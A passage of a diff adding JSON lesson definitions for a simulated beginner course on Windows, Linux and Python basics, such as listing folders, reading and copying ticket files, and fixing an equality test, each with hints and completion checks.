+    "nudge": "On its own, with no folder name, it prints where you are.",
+    "why": "On a PC, the first mistake is acting in the wrong folder.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "cd",
+      "Prints C:\\Users\\analyst."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "cd"
+     ]
+    }
+   },
+   {
+    "id": "list",
+    "text": "List the names in this folder.",
+    "hint": "dir",
+    "nudge": "The list command takes no file name when you mean here.",
+    "why": "You need the names before you can open one.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "dir",
+      "Lists ticket.txt."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "dir"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-read",
+  "safety": "sim",
+  "title": "Read the ticket",
+  "kind": "cmd",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Print a file",
+  "card": "Open the ticket",
+  "intro": "ticket.txt is the job. Print it.",
+  "simplification": "A simulated command prompt. type prints a whole file. This window cannot search inside one.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/ticket.txt": {
+    "type": "file",
+    "content": "The printer on floor 2 is offline.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "read",
+    "text": "Print ticket.txt.",
+    "hint": "type ticket.txt",
+    "nudge": "Name the file. The command prints it to the screen.",
+    "why": "Read the ticket before you change anything.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "type ticket.txt",
+      "Prints the printer line."
+     ]
+    ],
+    "check": {
+     "read": "C:/Users/analyst/ticket.txt"
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-make",
+  "safety": "sim",
+  "title": "Make a folder for the notes",
+  "kind": "cmd",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Make a folder",
+  "card": "A folder called Notes",
+  "intro": "The ticket needs a place for notes. Make a folder called Notes.",
+  "simplification": "A simulated command prompt. mkdir makes one folder. It does not make a chain of new folders in one go.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "folder",
+    "text": "Make a folder called Notes.",
+    "hint": "mkdir Notes",
+    "nudge": "Name the new folder. You do not need to move into it.",
+    "why": "A folder keeps one job's files together.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "mkdir Notes",
+      "Creates Notes in the folder you are in."
+     ]
+    ],
+    "check": {
+     "exists": "C:/Users/analyst/Notes"
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-del",
+  "safety": "sim",
+  "title": "Remove the old ticket",
+  "kind": "cmd",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Delete a file",
+  "card": "old.txt is finished",
+  "intro": "old.txt is a finished ticket. Remove it. There is no recycle bin here.",
+  "simplification": "A simulated command prompt. del removes a file. It does not remove a folder, and nothing goes to a recycle bin.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/old.txt": {
+    "type": "file",
+    "content": "Finished. Safe to remove.\n"
+   },
+   "C:/Users/analyst/Notes": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "remove",
+    "text": "Remove old.txt. Leave the Notes folder.",
+    "hint": "del old.txt",
+    "nudge": "Delete the file named old.txt. A folder is not removed this way.",
+    "why": "Check the name. A deleted file does not come back.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "del old.txt",
+      "Deletes the file. Notes is a folder, so it stays."
+     ]
+    ],
+    "check": {
+     "missing": "C:/Users/analyst/old.txt"
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ip",
+  "safety": "sim",
+  "title": "The address of this PC",
+  "kind": "cmd",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Read the PC's address",
+  "card": "What address is this PC using?",
+  "intro": "The ticket says the PC cannot reach the printer. Read the address this PC is using.",
+  "simplification": "ipconfig here is a fixed reply for this PC, not a live network card. A real prompt shows every adapter.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "ipconfig": "Windows IP Configuration\n\nEthernet adapter Ethernet:\n   IPv4 Address. . . . . . . . . . . : 192.168.1.50\n   Subnet Mask . . . . . . . . . . . : 255.255.255.0\n   Default Gateway . . . . . . . . . : 192.168.1.1",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "address",
+    "text": "Show this PC's address.",
+    "hint": "ipconfig",
+    "nudge": "One command prints the address, the mask and the gateway.",
+    "why": "You need the address before you can say whether the PC is on the right network.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "ipconfig",
+      "Prints 192.168.1.50, mask 255.255.255.0, gateway 192.168.1.1."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "ipconfig"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-find",
+  "safety": "sim",
+  "title": "Find the line",
+  "kind": "cmd",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 6,
+  "skill": "Find one word in a file",
+  "card": "Which line says offline?",
+  "intro": "ticket.txt has three lines. Find the one that says offline. You do not need the whole file.",
+  "simplification": "findstr searches one file and prints the matching lines. It does not search a folder, and this window has no pipes.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/ticket.txt": {
+    "type": "file",
+    "content": "The printer on floor 2 is offline.\nInk is low on the colour printer.\nThe scanner on floor 2 is fine.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "find",
+    "text": "Find the line in ticket.txt that says offline.",
+    "hint": "findstr offline ticket.txt",
+    "nudge": "Search the ticket for the word offline. The word comes first, then the file.",
+    "why": "findstr prints only the matching lines. The other two lines are not the fault.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "findstr offline ticket.txt",
+      "Prints the printer line and nothing else."
+     ]
+    ],
+    "check": {
+     "findstr": {
+      "path": "C:/Users/analyst/ticket.txt",
+      "text": "offline"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-copy",
+  "safety": "sim",
+  "title": "Copy the ticket",
+  "kind": "cmd",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Copy a file into a folder",
+  "card": "Keep a copy in Notes",
+  "intro": "Notes is ready. Copy ticket.txt into it. Leave the original where it is.",
+  "simplification": "copy makes a second file. It does not move the original, and it cannot copy a folder.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/Notes": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/ticket.txt": {
+    "type": "file",
+    "content": "The printer on floor 2 is offline.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "copy",
+    "text": "Copy ticket.txt into the Notes folder.",
+    "hint": "copy ticket.txt Notes",
+    "nudge": "Name the file, then the folder it should land in. The original stays put.",
+    "why": "A copy keeps the ticket with the notes without moving the original.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "copy ticket.txt Notes",
+      "Puts a copy at Notes\\ticket.txt. The original remains."
+     ]
+    ],
+    "check": {
+     "exists": "C:/Users/analyst/Notes/ticket.txt"
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-go",
+  "safety": "sim",
+  "title": "Go into the folder",
+  "kind": "cmd",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Change folder, then list it",
+  "card": "Move into Notes and see the copy",
+  "intro": "The copy is in Notes. Go into that folder, then list what is there.",
+  "simplification": "cd with a name changes folder. cd on its own only prints where you are. dir then lists that folder.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/Notes": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/Notes/ticket.txt": {
+    "type": "file",
+    "content": "The printer on floor 2 is offline.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "enter",
+    "text": "Go into the Notes folder.",
+    "hint": "cd Notes",
+    "nudge": "Name the folder. On its own, this command only prints where you are.",
+    "why": "Commands after this one act in the folder you moved to.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "cd Notes",
+      "The prompt becomes C:\\Users\\analyst\\Notes>."
+     ]
+    ],
+    "check": {
+     "cwd": "C:/Users/analyst/Notes"
+    }
+   },
+   {
+    "id": "list",
+    "text": "List the names in Notes.",
+    "hint": "dir",
+    "nudge": "List this folder now that you are in it.",
+    "why": "The copy should be here. The original is in the folder above.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "dir",
+      "Lists ticket.txt."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "dir"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-drill-find",
+  "safety": "sim",
+  "title": "The other line",
+  "kind": "cmd",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 4,
+  "skill": "Find a different word",
+  "card": "The scanner, not the printer",
+  "intro": "You already found the offline printer. This ticket also names a scanner that is fine. Find that line. One extra task, not a new path.",
+  "simplification": "findstr searches one file and prints the matching lines. It does not search a folder, and this window has no pipes.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/ticket.txt": {
+    "type": "file",
+    "content": "The printer on floor 2 is offline.\nInk is low on the colour printer.\nThe scanner on floor 2 is fine.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "find",
+    "text": "Find the line in ticket.txt that says scanner.",
+    "hint": "findstr scanner ticket.txt",
+    "nudge": "Search the ticket for the word scanner. The word comes first, then the file.",
+    "why": "A different word is a different line. The offline printer is not this one.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "findstr scanner ticket.txt",
+      "Prints the scanner line and nothing else."
+     ]
+    ],
+    "check": {
+     "findstr": {
+      "path": "C:/Users/analyst/ticket.txt",
+      "text": "scanner"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-py-eq",
+  "safety": "sim",
+  "title": "The whole value",
+  "kind": "terminal",
+  "category": "Python",
+  "track": "Python",
+  "minutes": 8,
+  "skill": "Test the whole value, not a piece of it",
+  "card": "do is not the same as down",
+  "intro": "status is the word down. match.py asks if it is exactly do. A piece of the word is not the whole word. Read it, run it, then change the test so it asks for the whole word.",
+  "simplification": "This stop adds if name == \"text\":. It is the whole value, not a word inside it. else: can sit under it. No !=, no and, no elif.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/match.py": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "status = \"down\"\nif status == \"do\":\n    print(\"serving\")\nelse:\n    print(\"check it\")\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "look",
+    "text": "Read match.py.",
+    "hint": "cat match.py",
+    "nudge": "Print the file. Look at the word on the right of the equals test.",
+    "why": "== asks if the whole value is that word. do is only the start of down.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "cat match.py",
+      "status is down. The if asks if it is exactly do."
+     ]
+    ],
+    "check": {
+     "read": "/home/analyst/match.py"
+    }
+   },
+   {
+    "id": "miss",
+    "text": "Run match.py. It prints check it.",
+    "hint": "python3 match.py",
+    "nudge": "Run it as it is. The test does not match, so the else runs.",
+    "why": "check it means down is not the same as do.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "python3 match.py",
+      "Prints check it."
+     ]
+    ],
+    "check": {
+     "pyOut": {
+      "path": "/home/analyst/match.py",
+      "out": "check it"
+     }
+    }
+   },
+   {
+    "id": "change",
+    "text": "Change the test so it asks if status is down.",
+    "hint": "sed -i 's/== \"do\"/== \"down\"/' match.py",
+    "nudge": "The test asks for do. Change that word to down, the whole value.",
+    "why": "The whole word matches. A piece of it does not.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "sed -i 's/== \"do\"/== \"down\"/' match.py",
+      "The if now asks if status is exactly down."
+     ]
+    ],
+    "check": {
+     "contains": {
+      "path": "/home/analyst/match.py",
+      "text": "== \"down\""
+     }
+    }
+   },
+   {
+    "id": "hit",
+    "text": "Run match.py again. It prints serving.",
+    "hint": "python3 match.py",
+    "nudge": "Run it again now that the test asks for the whole word.",
+    "why": "serving means the whole value matched, so the else was skipped.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "python3 match.py",
+      "Prints serving."
+     ]
+    ],
+    "check": {
+     "pyOut": {
+      "path": "/home/analyst/match.py",
+      "out": "serving"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-who",
+  "safety": "sim",
+  "title": "Who is logged in",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 4,
+  "skill": "Print the user you are",
+  "card": "Which account is this?",
+  "intro": "Before you change a file, check which account this prompt is using.",
+  "simplification": "A simulated Ubuntu-style shell. whoami prints the name only. It does not list groups.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   }
+  },
+  "tasks": [
+   {
+    "id": "who",
+    "text": "Print the name of the account you are using.",
+    "hint": "whoami",
+    "nudge": "One word. It prints the account, not the machine.",
+    "why": "The account decides which files you can change.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "whoami",
+      "Prints analyst."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "whoami"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-wc",
+  "safety": "sim",
+  "title": "How many lines",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 5,
+  "skill": "Count the lines in a file",
+  "card": "How long is the queue?",
+  "intro": "queue.txt is a list of jobs. Count the lines. Do not print the list.",
+  "simplification": "wc -l here prints only the number. A real shell also prints the file name.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/queue.txt": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "printer\nscanner\nbadge\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "count",
+    "text": "Count the lines in queue.txt.",
+    "hint": "wc -l queue.txt",
+    "nudge": "Ask for the line count of that file. You do not need to open it.",
+    "why": "The number tells you the size of the queue before you read it.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "wc -l queue.txt",
+      "Prints 3."
+     ]
+    ],
+    "check": {
+     "wc": {
+      "file": "/home/analyst/queue.txt",
+      "n": 3
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-sort",
+  "safety": "sim",
+  "title": "Put the names in order",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 5,
+  "skill": "Sort the lines of a file",
+  "card": "The names are out of order",
+  "intro": "names.txt is a list of accounts, not in order. Print them in order. Do not change the file.",
+  "simplification": "sort prints a new order. It does not rewrite the file unless you send the output somewhere, and this stop does not.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/names.txt": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "lin\nada\nbea\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "order",
+    "text": "Print the names in names.txt in order.",
+    "hint": "sort names.txt",
+    "nudge": "Sort the file onto the screen. Leave the file as it is.",
+    "why": "Order makes a repeated name easy to see.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "sort names.txt",
+      "Prints ada, then bea, then lin."
+     ]
+    ],
+    "check": {
+     "sorted": "ada\nbea\nlin"
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-cut",
+  "safety": "sim",
+  "title": "Just the addresses",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 6,
+  "skill": "Keep one column of a file",
+  "card": "The address is the first word",
+  "intro": "Each line of hosts.txt is an address, then a name. Print only the addresses.",
+  "simplification": "cut -d ' ' -f 1 keeps field 1, splitting on a space. It does not understand quoted fields.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/hosts.txt": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "192.168.1.50 printer\n192.168.1.9 scanner\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "col",
+    "text": "Print only the addresses from hosts.txt.",
+    "hint": "cut -d ' ' -f 1 hosts.txt",
+    "nudge": "Split each line on a space and keep the first field.",
+    "why": "The name is not the address. You want the column that is.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "cut -d ' ' -f 1 hosts.txt",
+      "Prints the two addresses."
+     ]
+    ],
+    "check": {
+     "fields": "192.168.1.50\n192.168.1.9"
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-cp",
+  "safety": "sim",
+  "title": "Keep a copy",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 5,
+  "skill": "Copy a file into a folder",
+  "card": "The original stays where it is",
+  "intro": "handover.txt should also live in the keep folder. Copy it. Leave the original.",
+  "simplification": "cp copies one file. It does not copy a folder.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/keep": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/handover.txt": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "Floor 2 printer is offline.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "copy",
+    "text": "Copy handover.txt into the keep folder.",
+    "hint": "cp handover.txt keep",
+    "nudge": "Name the file, then the folder. The original stays put.",
+    "why": "A copy keeps the note with the job without moving the original.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "cp handover.txt keep",
+      "Puts a copy in keep. handover.txt remains."
+     ]
+    ],
+    "check": {
+     "copied": {
+      "from": "/home/analyst/handover.txt",
+      "to": "/home/analyst/keep/handover.txt"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-mv",
+  "safety": "sim",
+  "title": "Rename the draft",
+  "kind": "terminal",
+  "category": "Linux",
+  "track": "Linux",
+  "minutes": 5,
+  "skill": "Rename a file",
+  "card": "draft.txt should be final.txt",
+  "intro": "The note is finished. Rename draft.txt to final.txt. There will be no draft.txt afterwards.",
+  "simplification": "mv of a file renames it. This terminal does not move a folder, and it will not overwrite a file that is already there.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/draft.txt": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "Finished note.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "rename",
+    "text": "Rename draft.txt to final.txt.",
+    "hint": "mv draft.txt final.txt",
+    "nudge": "The old name first, then the new name.",
+    "why": "After a rename the old name is gone. Check it before you do it.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "mv draft.txt final.txt",
+      "draft.txt is now final.txt."
+     ]
+    ],
+    "check": {
+     "moved": {
+      "from": "/home/analyst/draft.txt",
+      "to": "/home/analyst/final.txt"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "tool-py-ne",
+  "safety": "sim",
+  "title": "Not that word",
+  "kind": "terminal",
+  "category": "Python",
+  "track": "Python",
+  "minutes": 8,
+  "skill": "Test that a value is different",
+  "card": "Same word, so the test fails",
+  "intro": "status is down. differ.py asks if it is not down, which it is, so the else runs. Change the test so it asks if status is not up.",
+  "simplification": "This stop adds if name != \"text\":. else: can sit under it. No and, and no elif.",
+  "user": "analyst",
+  "host": "web-01",
+  "home": "/home/analyst",
+  "fs": {
+   "/": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home": {
+    "type": "dir",
+    "owner": "root",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst": {
+    "type": "dir",
+    "owner": "analyst",
+    "mode": "rwxr-xr-x"
+   },
+   "/home/analyst/differ.py": {
+    "type": "file",
+    "owner": "analyst",
+    "mode": "rw-r--r--",
+    "content": "status = \"down\"\nif status != \"down\":\n    print(\"changed\")\nelse:\n    print(\"same\")\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "look",
+    "text": "Read differ.py.",
+    "hint": "cat differ.py",
+    "nudge": "Print the file. The test and the value use the same word.",
+    "why": "!= is true only when the two sides differ.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "cat differ.py",
+      "status is down, and the if asks if it is not down."
+     ]
+    ],
+    "check": {
+     "read": "/home/analyst/differ.py"
+    }
+   },
+   {
+    "id": "same",
+    "text": "Run differ.py. It prints same.",
+    "hint": "python3 differ.py",
+    "nudge": "Run it as it is. The two sides are the same word, so the else runs.",
+    "why": "same means the != test was not true.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "python3 differ.py",
+      "Prints same."
+     ]
+    ],
+    "check": {
+     "pyOut": {
+      "path": "/home/analyst/differ.py",
+      "out": "same"
+     }
+    }
+   },
+   {
+    "id": "change",
+    "text": "Change the test so it asks if status is not up.",
+    "hint": "sed -i 's/!= \"down\"/!= \"up\"/' differ.py",
+    "nudge": "The test still says down. Change that word to up.",
+    "why": "down is not up, so the test becomes true.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "sed -i 's/!= \"down\"/!= \"up\"/' differ.py",
+      "The if now asks if status is not up."
+     ]
+    ],
+    "check": {
+     "contains": {
+      "path": "/home/analyst/differ.py",
+      "text": "!= \"up\""
+     }
+    }
+   },
+   {
+    "id": "hit",
+    "text": "Run differ.py again. It prints changed.",
+    "hint": "python3 differ.py",
+    "nudge": "Run it again now that the two sides differ.",
+    "why": "changed means the != test was true.",
+    "walk": [
+     [
+      "web-01",
+      "pc",
+      "python3 differ.py",
+      "Prints changed."
+     ]
+    ],
+    "check": {
+     "pyOut": {
+      "path": "/home/analyst/differ.py",
+      "out": "changed"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-who",
+  "safety": "sim",
+  "title": "Which account",
+  "kind": "cmd",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 4,
+  "skill": "Print the account you are using",
+  "card": "Which account is this prompt?",
+  "intro": "Before you change a file, check which account this prompt is using.",
+  "simplification": "whoami here prints the account name only, not the domain or the groups.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "who",
+    "text": "Print the account you are using.",
+    "hint": "whoami",
+    "nudge": "One word. It prints the account, not the computer.",
+    "why": "The account decides which files you can change.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "whoami",
+      "Prints analyst."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "whoami"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-echo",
+  "safety": "sim",
+  "title": "Leave a one-line note",
+  "kind": "cmd",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 4,
+  "skill": "Print a line you typed",
+  "card": "Say which desk is free",
+  "intro": "The board needs one line: Desk 4 is free. Print that line.",
+  "simplification": "echo prints the words you type. It does not save them to a file.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "say",
+    "text": "Print the line: Desk 4 is free.",
+    "hint": "echo Desk 4 is free",
+    "nudge": "Type the words after the print command. Nothing is saved.",
+    "why": "A one-line note is how you confirm what you are about to do.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "echo Desk 4 is free",
+      "Prints Desk 4 is free."
+     ]
+    ],
+    "check": {
+     "echo": "Desk 4 is free"
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-host",
+  "safety": "sim",
+  "title": "The name of this PC",
+  "kind": "cmd",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 4,
+  "skill": "Print the computer's name",
+  "card": "What is this PC called?",
+  "intro": "The ticket asks for the name of this PC, not its address.",
+  "simplification": "hostname prints the name given to this simulated PC. It does not look up a real network.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   }
+  },
+  "tasks": [
+   {
+    "id": "name",
+    "text": "Print the name of this PC.",
+    "hint": "hostname",
+    "nudge": "One word. It prints the computer's name, not the account.",
+    "why": "A ticket names the PC. The address is a different question.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "hostname",
+      "Prints PC-04."
+     ]
+    ],
+    "check": {
+     "ran": [
+      "hostname"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-move",
+  "safety": "sim",
+  "title": "Rename the old ticket",
+  "kind": "cmd",
+  "category": "Windows",
+  "track": "Windows",
+  "minutes": 5,
+  "skill": "Rename a file",
+  "card": "old.txt should be done.txt",
+  "intro": "The ticket is finished. Rename old.txt to done.txt. There will be no old.txt afterwards.",
+  "simplification": "move renames a file. It does not rename a folder here, and it will not overwrite a file that is already there.",
+  "user": "analyst",
+  "host": "PC-04",
+  "home": "C:/Users/analyst",
+  "fs": {
+   "C:": {
+    "type": "dir"
+   },
+   "C:/Users": {
+    "type": "dir"
+   },
+   "C:/Users/analyst": {
+    "type": "dir"
+   },
+   "C:/Users/analyst/old.txt": {
+    "type": "file",
+    "content": "Finished ticket.\n"
+   }
+  },
+  "tasks": [
+   {
+    "id": "rename",
+    "text": "Rename old.txt to done.txt.",
+    "hint": "move old.txt done.txt",
+    "nudge": "The old name first, then the new name.",
+    "why": "After a rename the old name is gone. Check it before you do it.",
+    "walk": [
+     [
+      "PC-04",
+      "pc",
+      "move old.txt done.txt",
+      "old.txt is now done.txt."
+     ]
+    ],
+    "check": {
+     "moved": {
+      "from": "C:/Users/analyst/old.txt",
+      "to": "C:/Users/analyst/done.txt"
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "win-ps-location",
